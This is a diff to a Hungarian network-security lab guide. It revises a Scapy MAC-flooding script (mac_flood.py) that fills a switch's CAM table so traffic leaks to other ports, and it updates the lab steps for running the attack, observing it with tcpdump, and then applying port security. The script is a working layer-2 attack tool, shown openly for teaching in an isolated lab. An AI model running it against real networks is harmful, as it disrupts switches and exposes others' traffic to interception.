@@ -1037,17 +1037,23 @@ Mind a 12 szkript **már a repóban van** az `attacker/` mappában — nem kell 
 
 ### 19.1 `mac_flood.py` — MAC address table overflow (1. fázis)
 
-Mire használod: véletlen forrás-MAC-okkal elárasztja a switch MAC-tábláját, ami egy idő után hub-módba vált.
+Mire használod: véletlen forrás-MAC-okkal elárasztja a switch MAC-tábláját. A keretek **cél‑MAC‑e a gateway unicast címe**, így a switch csak akkor küldi őket minden portra, ha a CAM megtelt. Broadcast cél esetén a switch úgyis minden portra továbbítana — az önmagában nem bizonyítana hub‑módot.
 
 ``` python
 #!/usr/bin/env python3
 """MAC flooding: véletlen forrás-MAC-okkal tölti a CAM-táblát.
-A switch egy idő után hub-módba vált, és minden keretet minden portra másol.
+A keretek cél-MAC-e a gateway unicast MAC-e (alapértelmezés: ARP-feloldás),
+így a switch csak akkor küldi őket minden portra, ha a CAM megtelt.
+Broadcast cél esetén a switch úgyis minden portra továbbítana, ezért az
+önmagában nem bizonyítaná a hub-módot.
 
-Futtatás: sudo python mac_flood.py eth0 10000
+Futtatás: sudo python mac_flood.py eth0 10000 [gateway_mac]
 """
 import random, sys
-from scapy.all import Ether, IP, UDP, sendp, conf
+from scapy.all import Ether, IP, UDP, sendp, conf, getmacbyip
+
+GATEWAY_IP = "172.16.10.1"
+ATTACKER_IP = "172.16.10.66"
 
 def rand_mac():
     return "02:%02x:%02x:%02x:%02x:%02x" % tuple(random.getrandbits(8) for _ in range(5))
@@ -1056,12 +1062,17 @@ def main():
     iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
     count = int(sys.argv[2]) if len(sys.argv) > 2 else 10000
     conf.iface = iface
-    print(f"[*] MAC flood indul: {count} keret a(z) {iface}-n...")
+    dst_mac = sys.argv[3] if len(sys.argv) > 3 else getmacbyip(GATEWAY_IP)
+    if not dst_mac:
+        print("[HIBA] Nem sikerült feloldani a gateway MAC-ét. Add meg 3. argumentumként: "
+              "sudo python mac_flood.py eth0 10000 <gateway-mac>", file=sys.stderr)
+        sys.exit(1)
+    print(f"[*] MAC flood indul: {count} keret a(z) {iface}-n, cél MAC: {dst_mac} ...")
     for i in range(count):
-        sendp(Ether(src=rand_mac(), dst="ff:ff:ff:ff:ff:ff") /
-              IP(src="172.16.10.66", dst="172.16.10.1") / UDP(), verbose=0)
-        if i % 1000 == 0:
-            print(f"[+] elküldve: {i}")
+        sendp(Ether(src=rand_mac(), dst=dst_mac) /
+              IP(src=ATTACKER_IP, dst=GATEWAY_IP) / UDP(dport=9), verbose=0)
+        if (i + 1) % 1000 == 0:
+            print(f"[+] elküldve: {i + 1}")
     print("[!] Kész. Nézd: 'show mac address-table count' a switchen.")
 
 if __name__ == "__main__":
@@ -1641,13 +1652,21 @@ A kimenetben szerepelnie kell: `transport input telnet ssh`. Ezzel a labor **ké
 
 ### 1. fázis — MAC flood (CAM overflow) → Port Security
 
+**(0) Előkészület:** jegyezd fel a gateway MAC‑címét: az R1-en `show interfaces GigabitEthernet0/1 | include Hardware` (a Gi0/1.10 subinterfész ugyanazt a MAC‑et használja), vagy a PC‑V-n `ping 172.16.10.1` után `arp -a`. A támadó szkript ezt automatikusan feloldja, és induláskor kiírja; opcionális 3. argumentumként (`sudo python attacker/mac_flood.py eth0 10000 <GW‑MAC>`) felülírható.
+
 **(1) Támadás** (ATTACKER):
 
 ``` bash
 sudo python attacker/mac_flood.py eth0 10000
 ```
 
-**(2) Megfigyelés:** a switch CAM-táblája megtelik, a switch elkezd mindenkinek mindent továbbítani → a PC-V-n idegen (nem neki címzett) forgalom jelenik meg. Linuxon `tcpdump -i eth0 -n`, Windowson Wireshark — szűrő nélkül (vagy `not arp` a zaj szűrésére) látszik a sok idegen keret.\
+**(2) Megfigyelés:** a CAM megtelik (S1: `show mac address-table count`, a sima 2960 ~8024 szabad bejegyzésből szinte 0 marad), és a switch már nem tanulja be az új forrás‑MAC‑eket. A gateway a véletlen forrás‑MAC‑ekről érkező UDP‑csomagokra ICMP port‑unreachable választ küld vissza; mivel ezek cél‑MAC‑e nincs a táblában, a switch *unknown unicast*‑ként az Fa0/1‑re (PC‑V) is kiküldi őket. A támadás elején, amíg a CAM még tanul, ugyanezek a válaszok csak a Fa0/3‑ra mennek vissza — a különbség így mérhető. Ha a gateway MAC‑bejegyzése is kiesik a táblából, a gatewaynek címzett támadó keretek is minden portra kerülnek.
+
+- Linux: `sudo tcpdump -i eth0 -n ether host <GW‑MAC>` (a szűrő a gateway MAC‑ét forrásként és célként is illeszti, így a visszatérő ICMP‑válaszokat is látod)
+- Windows / Wireshark display filter: `ether host <GW‑MAC>`
+
+> **Miért nem broadcast a cél?** Ha a támadó broadcast cél‑MAC‑re küldene, a switch akkor is minden portra továbbítaná a kereteket, ha a CAM üres lenne. Az „idegen forgalom” megjelenése így nem bizonyítaná a hub‑módot — ezért használ a szkript unicast célcímet. Ugyanilyen okból nem használunk `not arp` szűrőt: a generált forgalom IP/UDP, nem ARP.
+
 **(3) Védelem** (PC-A):
 
 ``` bash
